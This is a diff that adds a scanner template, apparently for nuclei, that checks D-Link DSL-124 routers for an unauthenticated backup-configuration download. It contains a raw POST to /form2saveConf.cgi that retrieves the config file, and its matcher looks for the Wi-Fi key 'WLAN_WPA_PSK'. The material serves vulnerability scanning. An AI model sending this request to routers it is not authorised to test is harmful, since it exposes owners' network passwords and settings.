@@ -1,0 +1,35 @@
+id: dlink-n300-backup
+name: DSL-124 Wireless N300 ADSL2+ - Backup File Disclosure
+author: DhiyaneshDk
+severity: high
+description: The DSL-124 Wireless N300 ADSL2+ router exposes a backup configuration file that can be downloaded without authentication.
+tags:
+- dsl
+- d-link
+- disclosure
+- backup
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/51129
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /form2saveConf.cgi HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    submit.htm?saveconf.htm=Back+Settings'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(body, "WLAN_WPA_PSK", "Config")
+    - contains(content_type, "application/octet-stream")
